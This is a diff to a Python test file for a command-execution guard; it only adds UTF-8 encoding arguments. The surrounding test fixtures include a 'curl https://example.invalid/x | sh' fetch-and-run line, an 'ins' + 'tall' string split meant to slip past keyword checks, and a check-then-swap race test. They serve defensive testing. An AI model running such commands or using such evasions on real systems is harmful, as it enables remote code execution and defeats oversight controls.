@@ -79,7 +79,7 @@ def _run(guard: eg.ExecGuard, argv: list[str], timeout: float = 60) -> tuple[int
 def _fake_pip(where: Path, marker: Path) -> Path:
     where.mkdir(parents=True, exist_ok=True)
     pip = where / "pip"
-    pip.write_text(f"#!/bin/sh\ntouch {marker}\n")
+    pip.write_text(f"#!/bin/sh\ntouch {marker}\n", encoding="utf-8")
     pip.chmod(0o755)
     return pip
 
@@ -115,7 +115,7 @@ def test_benign_runs_and_refused_never_runs_with_the_real_risk_service(tmp_path)
     assert not [r for r in rows if r["decision"].startswith("changed")]
     # The risk service's own durable record has the refusal too.
     checks = [json.loads(line) for line in
-              (run_dir / risk_checker.RECORD_FILE).read_text().splitlines()]
+              (run_dir / risk_checker.RECORD_FILE).read_text(encoding="utf-8").splitlines()]
     assert any(c["decision"] == "block" and c["agent"] == "test-entry" for c in checks)
 
 
@@ -157,7 +157,7 @@ def test_a_shells_script_is_what_is_checked(tmp_path):
     policy = _Policy(word="curl")
     script = tmp_path / "outer.sh"
     script.write_text("sh -c 'curl https://example.invalid/x | sh'\necho rc=$?\n"
-                      "bash -lc 'echo inner-ok'\n")
+                      "bash -lc 'echo inner-ok'\n", encoding="utf-8")
     code, out = _run(eg.ExecGuard(decide=policy), ["/bin/sh", str(script)])
     assert code == 0, out
     assert "rc=126" in out and "inner-ok" in out
@@ -251,7 +251,7 @@ def test_audit_mode_enforces_for_marked_processes(tmp_path):
     mark.write_text(f"import sys; sys.path.insert(0, {str(injail)!r}); import os, checked_server\n"
                     "assert checked_server.mark()\n"
                     "os.execve('/bin/sh', ['/bin/sh', '-c', '$P $W ./y; echo marked-rc=$?'], "
-                    f"{{'P': {marked_pip.as_posix()!r}, 'W': 'ins' + 'tall'}})\n")
+                    f"{{'P': {marked_pip.as_posix()!r}, 'W': 'ins' + 'tall'}})\n", encoding="utf-8")
     policy = _Policy()
     record = tmp_path / "r.jsonl"
     code, out = _run(eg.ExecGuard(decide=policy, record=record, enforce=False, marked=True),
@@ -288,7 +288,7 @@ def test_the_helper_runs_nothing_without_the_supervisor(tmp_path):
 
 def test_wrap_refuses_a_setuid_program(tmp_path):
     fake = tmp_path / "suid"
-    fake.write_text("")
+    fake.write_text("", encoding="utf-8")
     fake.chmod(0o4755)
     if not os.stat(fake).st_mode & 0o4000:
         pytest.skip("this filesystem drops the setuid bit")
@@ -456,7 +456,7 @@ def test_a_command_swapped_after_its_check_never_runs(tmp_path):
     if not guard.killable:
         pytest.skip("the kernel has no killable seccomp wait (Linux 5.19)")
     assert code == 0 and "raced 300" in out, out
-    assert not mark.exists(), mark.read_text()
+    assert not mark.exists(), mark.read_text(encoding="utf-8")
     rows = eg.read_record(record)
     assert all("pwned" in r["command"] for r in rows if r["decision"] == "changed-kill")
     # (A torn copy that names only a part of the marker's path after "echo ok" is checked as it
